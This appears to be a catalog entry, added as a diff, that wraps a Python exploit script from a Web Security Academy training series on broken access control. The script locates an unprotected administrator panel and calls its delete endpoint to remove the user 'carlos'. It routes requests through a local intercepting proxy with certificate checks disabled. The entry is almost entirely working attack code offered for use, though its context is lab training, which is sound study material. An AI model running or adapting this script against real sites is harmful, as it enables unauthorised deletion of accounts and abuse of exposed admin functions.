@@ -1,0 +1,62 @@
+id: wsa/broken-access-control/lab-01/access-control-lab-01.py
+title: access-control-lab-01.py
+category: Payloads
+tool: null
+vuln_class: Broken Access Control
+tags:
+- wsa
+- broken-access-control
+- python
+source_repo: Web-Security-Academy-Series
+source_path: broken-access-control/lab-01/access-control-lab-01.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/broken-access-control/lab-01/access-control-lab-01.py
+source_license: GPL-3.0-or-later
+upstream_hash: cbc8d245275ad34e656ca9abf3343199aef1a6e0a36ca6175d3917d1725d5965
+ingest_hash: 3afb85d084bd6241a04b32e487d83edfb0f58bf44f9cb7baa64dc73c726d2026
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # access-control-lab-01.py
+
+  ```python
+  #!/usr/bin/env python3
+
+  import requests
+  import sys
+  import urllib3
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+  proxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}
+
+  def delete_user(url):
+      admin_panel_url = url + '/administrator-panel'
+      r = requests.get(admin_panel_url, verify=False, proxies=proxies)
+      if r.status_code == 200:
+          print('(+) Found the administrator panel!')
+          print('(+) Deleting Carlos user...')
+          delete_carlos_url = admin_panel_url + '/delete?username=carlos'
+          r = requests.get(delete_carlos_url, verify=False, proxies=proxies)
+          if r.status_code == 200:
+              print('(+) Carlos user delete!')
+
+          else:
+              print('(-) Could not delete user.')
+      else:
+          print('(-) Administrator panel not found.')
+          print('(-) Exiting the script...')
+
+  def main():
+      if len(sys.argv) != 2:
+          print("(+) Usage: %s <url>" % sys.argv[0])
+          print("(+) Example: %s www.example.com" % sys.argv[0])
+          sys.exit(-1)
+
+      url = sys.argv[1]
+      print("(+) Finding admin panel...")
+      delete_user(url)
+
+
+  if __name__ == "__main__":
+      main()
+  ```
